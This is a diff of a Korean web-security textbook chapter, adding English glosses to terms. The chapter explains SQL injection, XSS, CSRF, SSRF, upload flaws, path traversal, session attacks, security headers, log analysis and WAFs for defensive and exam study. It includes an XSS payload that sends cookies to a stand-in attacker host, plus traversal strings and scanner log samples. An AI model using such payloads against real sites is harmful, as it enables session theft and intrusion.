-<h3>UNION 기반 SQL 인젝션</h3>
+<h3>UNION 기반 SQL 인젝션(UNION-based SQL Injection)</h3>
 
 <figure class="fig">
 <svg viewBox="0 0 720 330" role="img" aria-labelledby="f23-12t" xmlns="http://www.w3.org/2000/svg"><title id="f23-12t">UNION SELECT로 다른 테이블의 데이터를 상품 화면에 붙여 출력하는 과정</title><defs><marker id="a23-12" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
@@ -527,7 +527,7 @@ if (rs.next()) { session.setAttribute("user", rs.getString("id")); }   // 한 �
 <figcaption><b>그림 23-12</b> UNION 기반 인젝션의 세 단계. ORDER BY 번호를 올려 가며 컬럼 수를 찾고, 원래 결과는 없는 번호로 비운 뒤 다른 테이블의 SELECT를 이어 붙이면 화면의 "상품명·가격" 칸에 회원 ID와 비밀번호 해시가 찍힌다(값은 예시).</figcaption>
 </figure>
 
-<p>공격자가 다른 테이블의 이름을 모를 때는 DB의 메타데이터(MySQL·MSSQL 등의 <code>information_schema.tables</code>, <code>information_schema.columns</code>)를 같은 방식으로 조회해 테이블·컬럼 이름부터 알아낸다. 그래서 로그에서 <code>UNION</code>, <code>information_schema</code>가 보이면 데이터 탈취 단계로 판단한다. 비밀번호를 해시로 저장하더라도 솔트 없는 단순 해시라면 사전 공격으로 원문이 드러나므로, 저장 방식(SECTION 05·09)도 피해 규모를 좌우한다.</p>
+<p>공격자가 다른 테이블의 이름을 모를 때는 DB의 메타데이터(MySQL·MSSQL 등의 <code>information_schema.tables</code>, <code>information_schema.columns</code>)를 같은 방식으로 조회해 테이블·컬럼 이름부터 알아낸다. 그래서 로그에서 <code>UNION</code>, <code>information_schema</code>가 보이면 데이터 탈취 단계로 판단한다. 비밀번호를 해시로 저장하더라도 솔트(Salt) 없는 단순 해시라면 사전 공격(Dictionary Attack)으로 원문이 드러나므로, 저장 방식(SECTION 05·09)도 피해 규모를 좌우한다.</p>
 
 <h3>블라인드(Blind) SQL 인젝션</h3>
 
@@ -665,7 +665,7 @@ ps2.setString(1, "%" + q + "%");</code></pre>
 <h2 id="s5">5. XSS(크로스 사이트 스크립팅)</h2>
 
 <div class="motive"><strong>왜 생겼나 — 무엇이 해결했나 — 무엇이 남았나</strong>
-게시판·검색·댓글처럼 사용자 입력을 다시 화면에 보여 주는 기능이 늘면서, 입력을 HTML에 그대로 끼워 넣는 코드가 흔해졌다. 브라우저는 서버가 보낸 HTML 안의 <code>&lt;script&gt;</code>를 "그 사이트가 보낸 코드"로 믿고 그 사이트의 권한(쿠키, DOM, 같은 출처 요청)으로 실행한다. 그래서 공격자의 스크립트가 <strong>피해자의 브라우저에서, 신뢰받는 사이트의 이름으로</strong> 실행된다. 이것이 XSS(Cross-Site Scripting)다. 처음 대책은 <code>&lt;script&gt;</code> 문자열을 지우는 블랙리스트 필터였으나 이벤트 핸들러(<code>onerror</code>), 대소문자, 인코딩으로 쉽게 우회되었다. 지금의 근본 대책은 <strong>출력하는 위치(문맥)에 맞는 인코딩</strong>이고, 그래도 놓친 곳을 대비해 브라우저가 스크립트 출처를 제한하는 <strong>CSP</strong>와 쿠키 탈취를 막는 <strong>HttpOnly</strong>를 겹쳐 쓴다. 스크립트가 실행되면 쿠키 말고도 화면 조작, 키 입력 가로채기, 피해자 이름으로 요청 보내기가 모두 가능하므로 HttpOnly만으로는 남는 위험이 크다.
+게시판·검색·댓글처럼 사용자 입력을 다시 화면에 보여 주는 기능이 늘면서, 입력을 HTML에 그대로 끼워 넣는 코드가 흔해졌다. 브라우저는 서버가 보낸 HTML 안의 <code>&lt;script&gt;</code>를 "그 사이트가 보낸 코드"로 믿고 그 사이트의 권한(쿠키, DOM, 같은 출처 요청)으로 실행한다. 그래서 공격자의 스크립트가 <strong>피해자의 브라우저에서, 신뢰받는 사이트의 이름으로</strong> 실행된다. 이것이 XSS(Cross-Site Scripting)다. 처음 대책은 <code>&lt;script&gt;</code> 문자열을 지우는 블랙리스트(Blacklist) 필터였으나 이벤트 핸들러(<code>onerror</code>), 대소문자, 인코딩으로 쉽게 우회되었다. 지금의 근본 대책은 <strong>출력하는 위치(문맥)에 맞는 인코딩</strong>이고, 그래도 놓친 곳을 대비해 브라우저가 스크립트 출처를 제한하는 <strong>CSP</strong>와 쿠키 탈취를 막는 <strong>HttpOnly</strong>를 겹쳐 쓴다. 스크립트가 실행되면 쿠키 말고도 화면 조작, 키 입력 가로채기, 피해자 이름으로 요청 보내기가 모두 가능하므로 HttpOnly만으로는 남는 위험이 크다.
 </div>
 
 <h3>저장형(Stored) XSS</h3>
@@ -689,7 +689,7 @@ ps2.setString(1, "%" + q + "%");</code></pre>
 <path d="M490 270H648" class="ln-bad" marker-end="url(#b23-16)"/>
 <text x="360" y="312" class="t-c t-s">한 번 저장하면 글을 여는 모든 사용자가 피해자가 된다(관리자 포함)</text>
 </svg>
-<figcaption><b>그림 23-16</b> 저장형 XSS. 공격 스크립트가 서버에 저장되어 있다가 조회하는 사람마다 전달된다. 피해자는 링크를 누르지 않고 글을 읽기만 해도 당한다.</figcaption>
+<figcaption><b>그림 23-16</b> 저장형 XSS(Stored XSS). 공격 스크립트가 서버에 저장되어 있다가 조회하는 사람마다 전달된다. 피해자는 링크를 누르지 않고 글을 읽기만 해도 당한다.</figcaption>
 </figure>
 
 <p>예시 입력은 다음과 같은 형태다. 실제 공격은 쿠키 전송 대신 키 입력 가로채기나 관리자 기능 호출을 하기도 한다.</p>
@@ -701,7 +701,7 @@ Content-Type: application/x-www-form-urlencoded
 title=hello&amp;content=%3Cscript%3Enew+Image().src%3D'http%3A%2F%2Fevil.example%2Fc%3F'%2Bdocument.cookie%3C%2Fscript%3E</code></pre>
 
 <ul>
-<li>5행: URL 인코딩된 본문이다. 디코딩하면 <code>&lt;script&gt;new Image().src='http://evil.example/c?'+document.cookie&lt;/script&gt;</code>가 된다(<code>%3C</code> = <code>&lt;</code>, <code>%3E</code> = <code>&gt;</code>, <code>%2F</code> = <code>/</code>, <code>%3D</code> = <code>=</code>, <code>%2B</code> = <code>+</code>, <code>+</code> = 공백).</li>
+<li>5행: URL 인코딩(URL Encoding)된 본문이다. 디코딩하면 <code>&lt;script&gt;new Image().src='http://evil.example/c?'+document.cookie&lt;/script&gt;</code>가 된다(<code>%3C</code> = <code>&lt;</code>, <code>%3E</code> = <code>&gt;</code>, <code>%2F</code> = <code>/</code>, <code>%3D</code> = <code>=</code>, <code>%2B</code> = <code>+</code>, <code>+</code> = 공백).</li>
 <li>스크립트는 이미지 요청을 가장해 <code>document.cookie</code> 값을 공격자 서버의 URL 쿼리로 보낸다. 세션 쿠키에 HttpOnly가 있으면 <code>document.cookie</code>에 그 쿠키가 나타나지 않는다.</li>
 <li>POST 본문이므로 웹 서버 접근 로그에는 <code>POST /board/write</code>만 남는다. 저장형 XSS는 DB의 게시물 내용이나 WAF 로그로 찾는다.</li>
 </ul>
@@ -724,7 +724,7 @@ title=hello&amp;content=%3Cscript%3Enew+Image().src%3D'http%3A%2F%2Fevil.example
 <rect x="250" y="214" width="140" height="40" rx="4" class="bx-cipher"/><text x="320" y="230" class="t-c t-s">④ shop.example</text><text x="320" y="246" class="t-c t-s">권한으로 실행</text>
 <text x="360" y="292" class="t-c t-s">저장되지 않는다. 링크를 누른 그 사람에게만, 그 요청에 대해서만 일어난다</text>
 </svg>
-<figcaption><b>그림 23-17</b> 반사형 XSS. 공격 문자열이 요청의 일부로 서버에 갔다가 응답에 그대로 "반사"되어 돌아온다. 링크의 도메인이 진짜 사이트이므로 피해자가 의심하기 어렵다.</figcaption>
+<figcaption><b>그림 23-17</b> 반사형 XSS(Reflected XSS). 공격 문자열이 요청의 일부로 서버에 갔다가 응답에 그대로 "반사"되어 돌아온다. 링크의 도메인이 진짜 사이트이므로 피해자가 의심하기 어렵다.</figcaption>
 </figure>
 
 <pre><code>&lt;!-- search.jsp : 취약 --&gt;
@@ -753,7 +753,7 @@ title=hello&amp;content=%3Cscript%3Enew+Image().src%3D'http%3A%2F%2Fevil.example
 <path d="M458 126H422" class="ln" marker-end="url(#a23-18)"/>
 <rect x="460" y="180" width="240" height="82" rx="8" class="bx-proc"/><text x="580" y="202" class="t-c t-s">대책</text><text x="580" y="222" class="t-c t-s">innerHTML 대신 textContent</text><text x="580" y="240" class="t-c t-s">클라이언트 측 인코딩·검증</text><text x="580" y="256" class="t-c t-s">CSP</text>
 </svg>
-<figcaption><b>그림 23-18</b> DOM 기반 XSS. 취약점이 서버 응답이 아니라 페이지의 자바스크립트에 있다. 프래그먼트(#)를 쓰면 공격 문자열이 서버 로그와 서버 측 필터 어디에도 나타나지 않는다. innerHTML로 넣은 <code>&lt;script&gt;</code> 태그는 실행되지 않으므로 이벤트 핸들러 형태를 쓴다.</figcaption>
+<figcaption><b>그림 23-18</b> DOM 기반 XSS(DOM-based XSS). 취약점이 서버 응답이 아니라 페이지의 자바스크립트에 있다. 프래그먼트(#)를 쓰면 공격 문자열이 서버 로그와 서버 측 필터 어디에도 나타나지 않는다. innerHTML로 넣은 <code>&lt;script&gt;</code> 태그는 실행되지 않으므로 이벤트 핸들러 형태를 쓴다.</figcaption>
 </figure>
 
 <pre><code>// main.js : 취약
@@ -836,7 +836,7 @@ document.getElementById("hello").textContent = "환영합니다, " + name;</code
 <figcaption><b>그림 23-20</b> CSP(Content Security Policy). 서버가 응답 헤더로 "이 페이지는 이 출처의 스크립트만 실행한다"고 선언하면 브라우저가 나머지를 차단한다. 'unsafe-inline'을 넣으면 인라인 스크립트 차단 효과가 사라진다.</figcaption>
 </figure>
 
-<p>CSP는 서버가 정책을 선언하고 <strong>브라우저가 집행</strong>하는 다층 방어 수단이다. 인코딩을 놓친 곳이 있어도 주입된 스크립트가 실행되지 않게 하지만, 정책이 느슨하면(<code>'unsafe-inline'</code>, 와일드카드 출처) 효과가 없고 CSP를 지원하지 않는 환경도 있으므로 출력 인코딩을 대신하지 못한다. <code>frame-ancestors</code> 지시어로 클릭재킹도 막을 수 있다(11절). <code>Content-Security-Policy-Report-Only</code> 헤더는 차단하지 않고 위반 보고만 받아, 정책을 시험 적용할 때 쓴다.</p>
+<p>CSP는 서버가 정책을 선언하고 <strong>브라우저가 집행</strong>하는 다층 방어 수단이다. 인코딩을 놓친 곳이 있어도 주입된 스크립트가 실행되지 않게 하지만, 정책이 느슨하면(<code>'unsafe-inline'</code>, 와일드카드 출처) 효과가 없고 CSP를 지원하지 않는 환경도 있으므로 출력 인코딩을 대신하지 못한다. <code>frame-ancestors</code> 지시어로 클릭재킹(Clickjacking)도 막을 수 있다(11절). <code>Content-Security-Policy-Report-Only</code> 헤더는 차단하지 않고 위반 보고만 받아, 정책을 시험 적용할 때 쓴다.</p>
 
 <p>HttpOnly는 SECTION 13의 그림 13-47처럼 스크립트가 쿠키를 읽지 못하게 할 뿐이다. 스크립트는 여전히 실행되므로 피해자 화면을 바꾸거나, 피해자 세션으로 같은 사이트에 요청(글쓰기·비밀번호 변경)을 보낼 수 있다.</p>
 
@@ -906,7 +906,7 @@ document.getElementById("hello").textContent = "환영합니다, " + name;</code
 <tbody>
 <tr><th>CSRF 토큰</th><td>예측 불가능한 값을 폼·헤더에 넣고 서버가 세션 값과 비교</td><td><strong>근본 대책.</strong> 토큰을 URL(GET)에 넣으면 Referer·로그로 샌다. XSS가 있으면 무력</td></tr>
 <tr><th>SameSite 쿠키</th><td>교차 사이트 요청에 쿠키를 싣지 않음(Strict, Lax)</td><td>보조 대책. 같은 사이트의 하위 도메인 공격은 막지 못하고, Lax는 최상위 GET 이동에 쿠키를 싣는다</td></tr>
-<tr><th>재인증·추가 인증</th><td>이체·비밀번호 변경 시 현재 비밀번호, OTP, CAPTCHA 요구</td><td>공격자가 그 값을 모르므로 확실하지만 사용성 비용이 크다. 중요 기능에만</td></tr>
+<tr><th>재인증·추가 인증</th><td>이체·비밀번호 변경 시 현재 비밀번호, OTP(One-Time Password), CAPTCHA(Completely Automated Public Turing test to tell Computers and Humans Apart) 요구</td><td>공격자가 그 값을 모르므로 확실하지만 사용성 비용이 크다. 중요 기능에만</td></tr>
 <tr><th>Origin·Referer 검사</th><td>요청을 일으킨 출처가 자기 사이트인지 확인</td><td>보조 대책. 헤더가 빠지는 경우를 어떻게 처리할지 정해야 한다</td></tr>
 <tr><th>상태 변경은 POST 이상</th><td>GET 요청은 조회만</td><td>이것만으로는 막지 못한다(자동 제출 폼)</td></tr>
 </tbody>
@@ -936,7 +936,7 @@ document.getElementById("hello").textContent = "환영합니다, " + name;</code
 <h2 id="s7">7. SSRF(서버 측 요청 위조)</h2>
 
 <div class="motive"><strong>왜 생겼나 — 무엇이 해결했나 — 무엇이 남았나</strong>
-웹 애플리케이션이 "URL을 주면 서버가 대신 가져오는" 기능(링크 미리보기, 원격 이미지 가져오기, 웹훅, PDF 변환)을 갖추면서 서버가 HTTP 클라이언트 역할도 하게 되었다. 서버는 방화벽 안쪽에 있어 외부에서 닿지 않는 내부 관리 페이지, 내부 API, 클라우드의 <strong>인스턴스 메타데이터 서비스</strong>에 접근할 수 있다. 사용자가 준 URL을 확인 없이 요청하면 공격자는 서버를 <strong>내부망으로 들어가는 대리인</strong>으로 쓴다. CSRF가 "피해자 브라우저"를 시키는 것이라면 SSRF는 "서버"를 시킨다. 클라우드 확산으로 피해가 커져 OWASP 2021판에서 독립 범주(A10)가 되었다. 대책은 목적지 허용 목록과 내부 대역 차단이며, 리다이렉트나 DNS 재바인딩으로 검사를 피해 가는 우회가 남아 네트워크 분리와 메타데이터 서비스 보호(토큰 요구)를 함께 쓴다.
+웹 애플리케이션이 "URL을 주면 서버가 대신 가져오는" 기능(링크 미리보기, 원격 이미지 가져오기, 웹훅, PDF 변환)을 갖추면서 서버가 HTTP 클라이언트 역할도 하게 되었다. 서버는 방화벽(Firewall) 안쪽에 있어 외부에서 닿지 않는 내부 관리 페이지, 내부 API, 클라우드의 <strong>인스턴스 메타데이터 서비스(IMDS, Instance Metadata Service)</strong>에 접근할 수 있다. 사용자가 준 URL을 확인 없이 요청하면 공격자는 서버를 <strong>내부망으로 들어가는 대리인</strong>으로 쓴다. CSRF가 "피해자 브라우저"를 시키는 것이라면 SSRF는 "서버"를 시킨다. 클라우드 확산으로 피해가 커져 OWASP 2021판에서 독립 범주(A10)가 되었다. 대책은 목적지 허용 목록과 내부 대역 차단이며, 리다이렉트나 DNS(Domain Name System) 재바인딩으로 검사를 피해 가는 우회가 남아 네트워크 분리와 메타데이터 서비스 보호(토큰 요구)를 함께 쓴다.
 </div>
 
 <figure class="fig">
@@ -992,7 +992,7 @@ out.print(r.body());</code></pre>
 <!-- ====================================================== 8 -->
 <h2 id="s8">8. 파일 업로드·다운로드와 디렉터리 리스팅</h2>
 
-<h3>파일 업로드 취약점과 웹셸</h3>
+<h3>파일 업로드 취약점(File Upload Vulnerability)과 웹셸</h3>
 
 <div class="motive"><strong>왜 생겼나 — 무엇이 해결했나 — 무엇이 남았나</strong>
 게시판 첨부, 프로필 사진처럼 사용자가 파일을 올리는 기능은 업로드한 파일을 <strong>웹 문서 디렉터리 아래에</strong> 원래 이름 그대로 저장하는 방식으로 시작했다. 그런데 웹 서버는 <code>.jsp</code>, <code>.php</code>, <code>.asp</code> 확장자를 만나면 그 파일을 내려보내는 대신 <strong>실행</strong>한다. 그래서 서버 명령을 실행하는 스크립트(웹셸, web shell)를 올리고 그 URL을 호출하면 웹 서버 계정 권한으로 원격 명령 실행이 가능해진다. 처음 대책은 확장자 블랙리스트나 Content-Type 검사였지만, 대소문자(<code>.PhP</code>), 대체 확장자(<code>.phtml</code>, <code>.jspx</code>), 이중 확장자, Content-Type 위조로 우회되었다. 지금의 원칙은 <strong>허용 확장자 목록 + 실행되지 않는 곳에 저장 + 이름 바꾸기</strong>다. 그래도 이미지 처리 라이브러리의 취약점, 다른 취약점(경로 조작)과의 결합이 남는다.
@@ -1044,7 +1044,7 @@ db.insert(fileId, originalName, saved);                   // 다운로드는 fil
 
 <ul>
 <li>2~3행: 마지막 확장자를 소문자로 바꾼 뒤 <strong>허용 목록</strong>과 비교한다. 크기 제한은 디스크 고갈(DoS)도 막는다.</li>
-<li>4행: 파일 시그니처 확인은 보조 수단이다. 정상 이미지 뒤에 스크립트를 붙인 파일도 있으므로 이것만 믿지 않는다.</li>
+<li>4행: 파일 시그니처(Signature) 확인은 보조 수단이다. 정상 이미지 뒤에 스크립트를 붙인 파일도 있으므로 이것만 믿지 않는다.</li>
 <li>5~6행: 이름을 난수로 바꾸고 <strong>웹 루트 밖</strong>에 저장하면 URL로 직접 호출할 수 없다.</li>
 <li>7행: 원래 이름은 DB에만 두고, 다운로드는 파일 ID로 처리한다(다음 절).</li>
 <li>웹 루트 안에 둘 수밖에 없다면 업로드 디렉터리의 스크립트 실행 권한을 웹 서버 설정에서 끈다(SECTION 22).</li>
@@ -1107,7 +1107,7 @@ sendFile(response, new File(STORE_DIR, info.savedName()));</code></pre>
 
 <ul>
 <li>3행: 입력을 그대로 경로에 이어 붙인다. SQL 인젝션과 구조가 같다. 해석기가 SQL 파서 대신 파일 시스템일 뿐이다.</li>
-<li>7~9행: <code>getCanonicalFile()</code>은 <code>..</code>, <code>.</code>, 심볼릭 링크를 모두 해석한 실제 경로를 돌려준다. 그 결과가 기준 디렉터리로 시작하는지 비교한다. 문자열을 정규화하기 <strong>전에</strong> 검사하면 인코딩·우회 표기로 빠져나간다.</li>
+<li>7~9행: <code>getCanonicalFile()</code>은 <code>..</code>, <code>.</code>, 심볼릭 링크(Symbolic Link)를 모두 해석한 실제 경로를 돌려준다. 그 결과가 기준 디렉터리로 시작하는지 비교한다. 문자열을 정규화하기 <strong>전에</strong> 검사하면 인코딩·우회 표기로 빠져나간다.</li>
 <li>12~14행: 사용자는 파일 번호만 보내고, 실제 경로는 서버가 DB에서 찾는다. 경로 조작이 원천적으로 불가능하고, 소유자 확인(접근통제)까지 함께 한다.</li>
 </ul>
 
@@ -1151,7 +1151,7 @@ sendFile(response, new File(STORE_DIR, info.savedName()));</code></pre>
 
 <div class="trap"><strong>시험 함정</strong>
 <ul>
-<li>업로드 대책으로 "확장자 블랙리스트"나 "Content-Type 검사"를 고르면 틀린다. 허용 목록(화이트리스트)과 실행 권한 제거, 웹 루트 밖 저장이 정답 쪽이다.</li>
+<li>업로드 대책으로 "확장자 블랙리스트"나 "Content-Type 검사"를 고르면 틀린다. 허용 목록(화이트리스트, Whitelist)과 실행 권한 제거, 웹 루트 밖 저장이 정답 쪽이다.</li>
 <li>경로 조작의 대표 문자열은 <code>../</code>이고 URL 인코딩은 <code>%2e%2e%2f</code>다. <code>%2e</code> = <code>.</code>, <code>%2f</code> = <code>/</code>, <code>%5c</code> = <code>\</code>.</li>
 <li>디렉터리 리스팅을 막는 Apache 설정은 <code>Options -Indexes</code>(또는 Options에서 Indexes를 빼기)다. <code>FollowSymLinks</code>는 심볼릭 링크 추적에 관한 옵션이다.</li>
 <li>LFI·RFI는 파일을 "포함해 실행", 경로 조작은 파일을 "읽기"다.</li>
@@ -1241,7 +1241,7 @@ HTTP 위의 로그인 상태는 세션 ID 하나에 달려 있다(그림 23-7). 
 <text x="20" y="328" class="t-s">로그인 성공 → 기존 세션 ABC 폐기 → 새 SID=XYZ 발급(Set-Cookie). 공격자가 아는 ABC는 익명 세션이거나 무효이므로 t4가 실패한다.</text>
 <text x="20" y="344" class="t-s">함께: URL로 세션 ID를 받지 않는다 · 서버가 발급하지 않은 ID는 거부한다</text>
 </svg>
-<figcaption><b>그림 23-28</b> 세션 고정. 세션 하이재킹이 "피해자가 받은 ID를 훔치는" 것이라면, 세션 고정은 "공격자가 아는 ID를 피해자가 쓰게 만드는" 것이다. 순서가 반대일 뿐 결과는 같다.</figcaption>
+<figcaption><b>그림 23-28</b> 세션 고정. 세션 하이재킹(Session Hijacking)이 "피해자가 받은 ID를 훔치는" 것이라면, 세션 고정은 "공격자가 아는 ID를 피해자가 쓰게 만드는" 것이다. 순서가 반대일 뿐 결과는 같다.</figcaption>
 </figure>
 
 <pre><code>// Java Servlet: 로그인 성공 처리
@@ -1267,7 +1267,7 @@ session_regenerate_id(true);    // true: 이전 세션 데이터 삭제</code></
 <tr><td>세션 하이재킹</td><td>도청, XSS로 쿠키 탈취</td><td>HTTPS + Secure, HttpOnly, XSS 제거</td></tr>
 <tr><td>세션 고정</td><td>로그인 전후 ID가 같다, URL로 ID 수용</td><td><strong>로그인 시 재발급</strong>, URL 세션 ID 금지</td></tr>
 <tr><td>세션 만료 미흡</td><td>유휴 시간 무제한, 로그아웃 시 서버 세션 유지</td><td>유휴 타임아웃, 절대 만료 시간, 서버 측 폐기</td></tr>
-<tr><td>무차별 대입 허용</td><td>로그인 시도 횟수 제한 없음</td><td>계정 잠금·지연, CAPTCHA, 다중 인증(SECTION 11)</td></tr>
+<tr><td>무차별 대입 허용</td><td>로그인 시도 횟수 제한 없음</td><td>계정 잠금(Account Lockout)·지연, CAPTCHA, 다중 요소 인증(MFA, Multi-Factor Authentication, SECTION 11)</td></tr>
 <tr><td>취약한 비밀번호 찾기</td><td>추측 가능한 질문만으로 재설정</td><td>등록된 수단으로 일회용 링크·코드 발송</td></tr>
 </tbody>
 </table>
@@ -1323,7 +1323,7 @@ if (o2 == null) { response.sendError(404); return; }</code></pre>
 <h2 id="s11">11. 보안 헤더</h2>
 
 <div class="motive"><strong>왜 등장했나</strong>
-앞 절의 대책은 모두 서버 코드를 고치는 것이다. 그러나 브라우저가 기본으로 하는 동작(다른 사이트가 내 페이지를 프레임에 넣어도 그려 줌, http로 접속하면 그대로 평문 전송, 내용을 보고 파일 형식을 추측함) 자체가 공격에 쓰이는 경우가 있다. 이런 동작은 서버가 바꿀 수 없으므로, 서버가 <strong>응답 헤더로 "이 페이지는 이렇게 다뤄라"라고 지시하고 브라우저가 따르는</strong> 방식이 차례로 표준화되었다. 보안 헤더는 코드의 취약점을 없애지는 못하고 공격이 성공하기 어렵게 만드는 다층 방어 수단이다. 브라우저가 지원하지 않거나 헤더가 빠진 응답에는 효과가 없다는 한계가 남는다.
+앞 절의 대책은 모두 서버 코드를 고치는 것이다. 그러나 브라우저가 기본으로 하는 동작(다른 사이트가 내 페이지를 프레임에 넣어도 그려 줌, http로 접속하면 그대로 평문 전송, 내용을 보고 파일 형식을 추측함) 자체가 공격에 쓰이는 경우가 있다. 이런 동작은 서버가 바꿀 수 없으므로, 서버가 <strong>응답 헤더로 "이 페이지는 이렇게 다뤄라"라고 지시하고 브라우저가 따르는</strong> 방식이 차례로 표준화되었다. 보안 헤더(Security Header)는 코드의 취약점을 없애지는 못하고 공격이 성공하기 어렵게 만드는 다층 방어 수단이다. 브라우저가 지원하지 않거나 헤더가 빠진 응답에는 효과가 없다는 한계가 남는다.
 </div>
 
 <h3>X-Frame-Options와 클릭재킹</h3>
@@ -1397,14 +1397,14 @@ if (o2 == null) { response.sendError(404); return; }</code></pre>
 <text x="350" y="182" class="t-s">&lt;script src&gt;로 불렀는데 형식이 JS가 아니면 차단</text>
 <text x="350" y="200" class="t-s">CSS도 text/css가 아니면 적용하지 않는다</text>
 </svg>
-<figcaption><b>그림 23-32</b> MIME 스니핑 차단. 값은 <code>nosniff</code> 하나뿐이다. 업로드 파일을 다른 형식으로 해석시키는 공격을 줄이며, 서버가 Content-Type을 정확히 보내는 것이 전제다.</figcaption>
+<figcaption><b>그림 23-32</b> MIME 스니핑(MIME Sniffing) 차단. 값은 <code>nosniff</code> 하나뿐이다. 업로드 파일을 다른 형식으로 해석시키는 공격을 줄이며, 서버가 Content-Type을 정확히 보내는 것이 전제다.</figcaption>
 </figure>
 
 <div class="tbl-wrap">
 <table>
 <thead><tr><th>헤더</th><th>예</th><th>막는 위협</th></tr></thead>
 <tbody>
-<tr><th>Strict-Transport-Security</th><td><code>max-age=31536000; includeSubDomains</code></td><td>SSL 스트리핑, 평문 접속, 인증서 오류 무시</td></tr>
+<tr><th>Strict-Transport-Security</th><td><code>max-age=31536000; includeSubDomains</code></td><td>SSL 스트리핑(SSL Stripping), 평문 접속, 인증서 오류 무시</td></tr>
 <tr><th>X-Frame-Options</th><td><code>DENY</code> / <code>SAMEORIGIN</code></td><td>클릭재킹</td></tr>
 <tr><th>X-Content-Type-Options</th><td><code>nosniff</code></td><td>MIME 스니핑을 이용한 스크립트 실행</td></tr>
 <tr><th>Content-Security-Policy</th><td><code>default-src 'self'; frame-ancestors 'none'</code></td><td>XSS 피해, 클릭재킹, 허용하지 않은 외부 리소스 로드</td></tr>
@@ -1470,7 +1470,7 @@ referrer-policy: strict-origin-when-cross-origin</code></pre>
 <text x="30" y="210" class="t-m t-s">LogFormat "%h %l %u %t \"%r\" %&gt;s %b \"%{Referer}i\" \"%{User-Agent}i\"" combined</text>
 <text x="30" y="227" class="t-s">공백으로 나누면 $1 IP · $4~$5 시각 · $6~$8 요청 줄 · $9 상태 코드 · $10 바이트 (awk 기준)</text>
 </svg>
-<figcaption><b>그림 23-33</b> Combined 로그 형식의 필드. 앞의 일곱 필드까지가 Common 형식이고, Combined는 Referer와 User-Agent를 더한다. 이 한 줄만으로 "작은따옴표(%27) 하나에 서버 오류(500)"라는 SQL 인젝션 탐색 흔적을 읽을 수 있다.</figcaption>
+<figcaption><b>그림 23-33</b> Combined 로그 형식(Combined Log Format)의 필드. 앞의 일곱 필드까지가 Common 형식이고, Combined는 Referer와 User-Agent를 더한다. 이 한 줄만으로 "작은따옴표(%27) 하나에 서버 오류(500)"라는 SQL 인젝션 탐색 흔적을 읽을 수 있다.</figcaption>
 </figure>
 
 <h3>URL 디코딩부터</h3>
@@ -1534,7 +1534,7 @@ referrer-policy: strict-origin-when-cross-origin</code></pre>
 198.51.100.90 - - [07/Dec/2026:02:10:02 +0900] "GET /.git/config HTTP/1.1" 200 302 "-" "Mozilla/5.00 (Nikto/2.5.0) (Evasions:None)"
 198.51.100.90 - - [07/Dec/2026:02:10:02 +0900] "OPTIONS / HTTP/1.1" 200 0 "-" "Mozilla/5.00 (Nikto/2.5.0) (Evasions:None)"</code></pre>
 <ul>
-<li>1초 안에 존재하지 않는 관리 페이지·백업 파일 경로를 연달아 요청하고 대부분 404다. 자동화된 웹 취약점 스캐너의 전형이다. User-Agent에 도구 이름이 그대로 남았다(User-Agent는 바꿀 수 있으므로 없다고 안심하지 않는다).</li>
+<li>1초 안에 존재하지 않는 관리 페이지·백업 파일 경로를 연달아 요청하고 대부분 404다. 자동화된 웹 취약점 스캐너(Vulnerability Scanner)의 전형이다. User-Agent에 도구 이름이 그대로 남았다(User-Agent는 바꿀 수 있으므로 없다고 안심하지 않는다).</li>
 <li>4행: <code>/.git/config</code>가 200이다. 웹 루트에 소스 저장소가 노출되어 있다는 뜻으로, 스캐닝 중 <strong>찾아낸 취약점</strong>이 이 줄이다.</li>
 <li>5행: OPTIONS로 허용 메서드를 조회했다.</li>
 </ul>
@@ -1605,7 +1605,7 @@ $ awk '$9 == 404 {print $1}' access.log | sort | uniq -c | sort -rn | head   # �
 <h2 id="s13">13. 웹 방화벽(WAF)</h2>
 
 <div class="motive"><strong>왜 등장했나 — 무엇이 남았나</strong>
-네트워크 방화벽은 IP·포트로 판단하므로 80·443 포트를 열어 두는 순간 그 안의 HTTP 내용에는 관여하지 않는다. IPS는 패킷의 패턴을 보지만 HTTP의 의미(파라미터, 인코딩, 세션)를 충분히 해석하지 못하고 HTTPS 안은 보지 못한다. 웹 애플리케이션 코드는 고치는 데 시간이 걸린다. 이 틈을 메우기 위해 <strong>HTTP를 완전히 해석해 요청·응답을 검사하는</strong> 웹 방화벽(WAF, Web Application Firewall)이 등장했다. 코드 수정 전까지 특정 취약점을 막는 가상 패치(virtual patch)로도 쓴다. 그러나 WAF는 패턴을 보는 장치라 인코딩·문법 변형으로 우회될 수 있고, 비즈니스 논리 결함(IDOR, 가격 변조)은 정상 요청과 모양이 같아 보지 못한다. 그래서 WAF는 시큐어 코딩을 <strong>대신하지 않는</strong> 보조 계층이다.
+네트워크 방화벽은 IP·포트로 판단하므로 80·443 포트를 열어 두는 순간 그 안의 HTTP 내용에는 관여하지 않는다. IPS(Intrusion Prevention System)는 패킷(Packet)의 패턴을 보지만 HTTP의 의미(파라미터, 인코딩, 세션)를 충분히 해석하지 못하고 HTTPS 안은 보지 못한다. 웹 애플리케이션 코드는 고치는 데 시간이 걸린다. 이 틈을 메우기 위해 <strong>HTTP를 완전히 해석해 요청·응답을 검사하는</strong> 웹 방화벽(WAF, Web Application Firewall)이 등장했다. 코드 수정 전까지 특정 취약점을 막는 가상 패치(virtual patch)로도 쓴다. 그러나 WAF는 패턴을 보는 장치라 인코딩·문법 변형으로 우회될 수 있고, 비즈니스 논리 결함(IDOR, 가격 변조)은 정상 요청과 모양이 같아 보지 못한다. 그래서 WAF는 시큐어 코딩을 <strong>대신하지 않는</strong> 보조 계층이다.
 </div>
 
 <figure class="fig">
@@ -1650,7 +1650,7 @@ $ awk '$9 == 404 {print $1}' access.log | sort | uniq -c | sort -rn | head   # �
 <thead><tr><th>구분</th><th>네트워크 방화벽</th><th>IPS</th><th>웹 방화벽(WAF)</th></tr></thead>
 <tbody>
 <tr><th>보는 계층</th><td>3·4계층(IP, 포트)</td><td>3~7계층 패킷 패턴</td><td>7계층 HTTP 의미(URI, 파라미터, 쿠키, 본문)</td></tr>
-<tr><th>HTTPS</th><td>상관없음(포트만)</td><td>복호화 없이는 내용을 못 봄</td><td>TLS를 종료하거나 인증서를 받아 복호화해 검사</td></tr>
+<tr><th>HTTPS</th><td>상관없음(포트만)</td><td>복호화(Decryption) 없이는 내용을 못 봄</td><td>TLS(Transport Layer Security)를 종료하거나 인증서를 받아 복호화해 검사</td></tr>
